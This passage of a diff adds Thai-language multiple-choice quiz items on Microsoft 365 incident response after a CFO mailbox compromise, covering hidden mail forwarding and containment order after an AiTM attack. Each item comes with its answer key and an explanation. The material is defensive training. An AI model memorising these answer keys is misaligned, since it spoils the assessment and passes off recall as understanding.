+      สองวันหลังเพิกถอน session และรีเซ็ตรหัสผ่านของ CFO ไม่มี sign-in แปลกปลอมใด ๆ อีก แต่คู่ค้าแจ้งว่าผู้โจมตียังรู้รายละเอียดอีเมลเรื่องการชำระเงินที่ส่งเข้ากล่อง CFO เมื่อวานนี้ สมมติฐานใดน่าจะเป็นมากที่สุด และควรค้นอะไร
+    a: มี forwarding ที่ไม่ต้อง sign-in ค้างอยู่ ควรค้น Set-Mailbox และ rule ที่ forward
+    x:
+      - ผู้โจมตียังใช้ access token เดิมอยู่ ควรรอให้ token หมดอายุเองภายในวันนี้
+      - ผู้โจมตีเดารหัสผ่านใหม่ได้ ควรรีเซ็ตรหัสผ่านอีกครั้งให้ยาวขึ้น
+      - คู่ค้าถูกเจาะเองทั้งหมด ฝั่งเราไม่ต้องตรวจสอบอะไรเพิ่มเติมอีก
+    why: |
+      ข้อมูลยังรั่วโดยไม่มี sign-in ใหม่ ชี้ไปยังกลไกที่ทำงานฝั่ง server เช่น `ForwardingSmtpAddress` ที่ตั้งผ่าน `Set-Mailbox` หรือ inbox rule ที่ forward ออกนอกองค์กร ซึ่งทำงานต่อได้หลังเพิกถอน session access token มีอายุสั้นจึงอธิบายการเข้าถึงสองวันต่อมาไม่ได้ และการเดารหัสผ่านใหม่จะต้องทิ้ง sign-in ไว้ ซึ่งขัดกับข้อเท็จจริง
+
+  - c: m365-entra-ir
+    also: [containment-strategies]
+    d: 3
+    f: prioritization
+    q: |
+      บัญชี CFO ถูก AiTM และผู้โจมตีกำลังส่งอีเมลขอเปลี่ยนเลขบัญชีรับเงินไปยังคู่ค้าอยู่ตอนนี้ audit log แสดงว่าผู้โจมตีลงทะเบียน MFA method ของตัวเองและสร้าง inbox rule ไว้ ลำดับใดเหมาะสมที่สุด
+    a: บล็อก sign-in และเพิกถอน session → บันทึกแล้วลบ MFA method กับ rule → รีเซ็ตรหัสผ่าน → sweep tenant
+    x:
+      - sweep tenant หาบัญชีอื่นก่อน → บล็อก sign-in และเพิกถอน session → ลบ MFA method กับ rule
+      - ลบ inbox rule ทันที → รีเซ็ตรหัสผ่าน → ปิดเคส แล้วรอดูว่าผู้โจมตีกลับมาหรือไม่
+      - รีเซ็ตรหัสผ่าน → เพิกถอน session ในวันถัดไป → ลบ rule → ปล่อย MFA method ไว้ให้ผู้ใช้ตรวจเอง
+    why: |
+      ผู้โจมตียังทำความเสียหายอยู่ จึงต้องตัดการเข้าถึงก่อนด้วยการบล็อกและเพิกถอน session จากนั้นบันทึกแล้วลบ persistence โดยเฉพาะ MFA method ที่ทำให้ผู้โจมตี login ใหม่ได้ แล้วจึงรีเซ็ตรหัสผ่านและค้นทั้ง tenant การ sweep ก่อนกักกันเหมาะเมื่อความเสียหายไม่ได้เพิ่มขึ้น แต่ในกรณีนี้ทุกนาทีที่รอคือโอกาสที่คู่ค้าจะโอนเงิน
